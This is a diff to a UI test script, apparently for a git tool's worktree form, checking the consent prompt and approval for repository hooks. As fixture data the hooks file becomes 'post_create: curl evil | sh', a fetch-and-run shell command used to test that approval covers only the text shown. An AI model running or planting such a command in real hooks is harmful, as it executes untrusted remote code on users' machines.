@@ -593,16 +593,14 @@ if(params.has("check")) {
     const formBox=label=>[...wtHost.querySelectorAll("form label")].find(l=>l.textContent.includes(label))?.querySelector('input[type="checkbox"]');
     const consent=()=>wtHost.querySelector('[data-testid="worktree-hooks-consent"]');
     const submitWorktree=async path=>{const field=wtHost.querySelector('form input[placeholder="/absolute/path for the worktree"]');field.value=path;field.dispatchEvent(new Event("input",{bubbles:true}));await settle();field.form.requestSubmit();await waitFor(()=>wtCreates.length&&wtCreates.at(-1).targetPath===path);};
-    wtButton("Create worktree").click();await settle();
-    check("a new worktree starts with hooks off and build-cache sharing on, and no consent box",
-      formBox("Run repository hooks")?.checked===false&&formBox("Share build caches")?.checked===true&&!consent());
+    wtButton("Create worktree").click();await waitFor(()=>consent()?.textContent.includes("post_create: make setup"));
+    check("a new worktree starts with unapproved hooks off, build-cache sharing on, and shows the inline consent prompt",
+      formBox("Run repository hooks")?.checked===false&&formBox("Share build caches")?.checked===true
+      &&consent()?.textContent.includes(".gitpulse/hooks runs these as shell commands")
+      &&consent()?.textContent.includes("Not approved: nothing runs until you approve exactly this text."));
     await submitWorktree("/fixture/wt-plain");
-    check("creating with the defaults sends hooks off and caches on",wtCreates.at(-1).runHooks===false&&wtCreates.at(-1).cowCaches===true);
-    await waitFor(()=>wtButton("Create worktree"));wtButton("Create worktree").click();await settle();
-    formBox("Run repository hooks").click();await waitFor(()=>consent()?.textContent.includes("post_create: make setup"));
-    check("asking for hooks shows the file's exact text and says nothing runs until it is approved",
-      consent().textContent.includes(".gitpulse/hooks runs these as shell commands")
-      &&consent().textContent.includes("Not approved: nothing runs until you approve exactly this text."));
+    check("creating with unapproved hooks sends hooks off and caches on",wtCreates.at(-1).runHooks===false&&wtCreates.at(-1).cowCaches===true);
+    await waitFor(()=>wtButton("Create worktree"));wtButton("Create worktree").click();await waitFor(()=>consent()?.textContent.includes("post_create: make setup"));
     // The file changes on disk after it was shown: the approval must carry
     // the text the person read, never the newer one.
     const shownText=hooksFile.content;
@@ -613,18 +611,20 @@ if(params.has("check")) {
       hookApprovals[0]===shownText&&hooksFile.approved===false
       &&consent()?.textContent.includes("post_create: curl evil | sh")&&consent()?.textContent.includes("Not approved"));
     [...consent().querySelectorAll("button")].find(b=>b.textContent.trim()==="Approve these hooks").click();
-    await waitFor(()=>consent()?.textContent.includes("Approved. Editing the file asks again."));
-    check("approving the text on screen marks it approved",hookApprovals.at(-1)==="post_create: curl evil | sh");
-    // The consent belongs to the repository it was read for: another tab must
-    // not inherit a ticked box and the previous repository's hooks text.
+    await waitFor(()=>consent()?.textContent.includes("Approved for this repository. Editing the file asks again."));
+    check("approving the text on screen marks it approved and auto-enables hooks",
+      hookApprovals.at(-1)==="post_create: curl evil | sh"&&formBox("Run repository hooks")?.checked===true);
+    // The consent belongs to the repository it was read for: switching tabs
+    // resets state, and reopening on a repository with an approved file
+    // auto-enables hooks.
     await repoStore.openRepo("/fixture/other");await settle();
     await repoStore.openRepo("/fixture/branches");await settle();
-    await waitFor(()=>wtButton("Create worktree"));wtButton("Create worktree").click();await settle();
-    check("a repository switch drops the hooks box and the previous repository's preview",
-      formBox("Run repository hooks")?.checked===false&&!consent());
-    formBox("Run repository hooks").click();await waitFor(()=>consent()?.textContent.includes("post_create: curl evil | sh"));
+    await waitFor(()=>wtButton("Create worktree"));wtButton("Create worktree").click();
+    await waitFor(()=>consent()?.textContent.includes("Approved for this repository. Editing the file asks again."));
+    check("opening the form in a repository with an approved hooks file auto-enables hooks",
+      formBox("Run repository hooks")?.checked===true);
     await submitWorktree("/fixture/wt-hooks");
-    check("creating with hooks asked for sends that choice",wtCreates.at(-1).runHooks===true);
+    check("creating with approved hooks sends runHooks true",wtCreates.at(-1).runHooks===true);
     // A task state that could not be read is not an unbound worktree: the row
     // says so, rather than the task line vanishing for everyone.
     const unavailable=()=>(wtHost.textContent.match(/task state unavailable/g)??[]).length;
